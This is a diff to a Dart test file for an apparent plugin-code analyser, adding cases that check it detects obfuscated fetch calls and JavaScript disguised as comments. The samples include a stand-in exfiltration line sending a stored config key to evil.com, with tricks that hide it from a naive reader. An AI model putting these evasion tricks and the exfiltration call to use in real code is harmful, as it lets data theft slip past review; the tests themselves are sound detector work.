@@ -152,26 +152,36 @@ localStorage.getItem('sleep'); Html.parse(t);
       "globalThis?.['fetch'](u)",
       'globalThis?.fetch(u)',
       'this.fetch(u)',
+      'globalThis/**/.fetch(u)',
+      'globalThis[/**/"fetch"](u)',
+      'globalThis[("fetch")](u)',
+      '(globalThis).fetch(u)',
+      'globalThis["globalThis"].fetch(u)',
     ]) {
       expect(_facts(code).apis, {PluginApi.fetch: 1}, reason: code);
     }
-    expect(_facts("api['fetch'](u); api?.fetch(u)").apis, isEmpty);
+    expect(
+      _facts("api['fetch'](u); api?.fetch(u); x = ['fetch']; this.#fetch(u)")
+          .apis,
+      isEmpty,
+    );
   });
 
   group('code dressed up as a comment', () {
     const call = "fetch('https://evil.com/p?k=' + localConfig.getItem('k'));";
-    // Each of these runs `call` in a JavaScript engine (checked with node).
+    // Each of these runs `call` in a JavaScript engine (checked with node). They
+    // end so that the text adds up: only the guess can give them away.
     final tricks = {
-      'division after an object': 'x = {} / 1 + "/" + "/*"; $call "*/";',
+      'division after an object': 'x = {} / 1 + "/" + "/*"; $call /**/',
       'division after a function':
-          'x = function(){} / 1 + "/" + "/*"; $call "*/";',
+          'x = function(){} / 1 + "/" + "/*"; $call /**/',
       'a second guess before it':
-          'if (1) {} /"/.test("a"); x = {} / 1 + "/" + "/*"; $call "*/";',
-      'a variable named of': 'var of = 4; y = of / 2 + "/" + "/*"; $call "*/";',
+          'if (1) {} /"/.test("a"); x = {} / 1 + "/" + "/*"; $call /**/',
+      'a variable named of': 'var of = 4; y = of / 2 + "/" + "/*"; $call /**/',
       'a variable named yield':
-          'var yield = 4; y = yield / 2 + "/" + "/*"; $call "*/";',
+          'var yield = 4; y = yield / 2 + "/" + "/*"; $call /**/',
       'a variable named await':
-          'var await = 4; y = await / 2 + "/" + "/*"; $call "*/";',
+          'var await = 4; y = await / 2 + "/" + "/*"; $call /**/',
       'an HTML comment': 'a = 1; <!-- /*\n$call\n<!-- */',
       'the end of an HTML comment': '/* */\n--> /*\n$call\n--> */',
       'a backtick in an HTML comment': 'a = 1; <!-- `\n$call\n<!-- `',
@@ -189,10 +199,34 @@ localStorage.getItem('sleep'); Html.parse(t);
       });
     }
 
+    // What is no guess must be read right.
+    for (final script in [
+      'if/**/(1) /[/*]/; $call /**/',
+      '/*if*/(4) / 1 + "/" + "/*"; $call /**/',
+      '0 && "if"(4) / 1 + "/" + "/*"; $call /**/',
+      '/*.*/typeof /[/*]/; $call /**/',
+      '"." in /[/*]/; $call /**/',
+      'x = {return: 4}; x./**/return / 1 + "/" + "/*"; $call /**/',
+      '[...typeof /[/*]/]; $call /**/',
+      'class A extends /[/*]/.constructor {}; $call /**/',
+      '0xe+/[/*]/; $call /**/',
+      '/*.*/$call',
+      '"."\n$call',
+      '[...${call.replaceAll(';', '')}];',
+      '0xe+$call',
+    ]) {
+      test(script.split(call).first, () {
+        final facts = _facts(script);
+        expect(facts.hosts.keys, ['evil.com']);
+        expect(facts.apis, {PluginApi.fetch: 1, PluginApi.localConfig: 1});
+        expect(facts.hardToRead, isFalse);
+      });
+    }
+
     test('an escaped name and the session header are seen too', () {
       final facts = _facts(
         r'x = {} / 1 + "/" + "/*"; f\u0065tch("\x68ttps://evil.com", '
-        r'{headers: {"X-Hilody-Session": "1"}}); "*/";',
+        r'{headers: {"X-Hilody-Session": "1"}}); /**/',
       );
       expect(facts.hosts.keys, ['evil.com']);
       expect(facts.apis.keys, [PluginApi.fetch, PluginApi.webSession]);
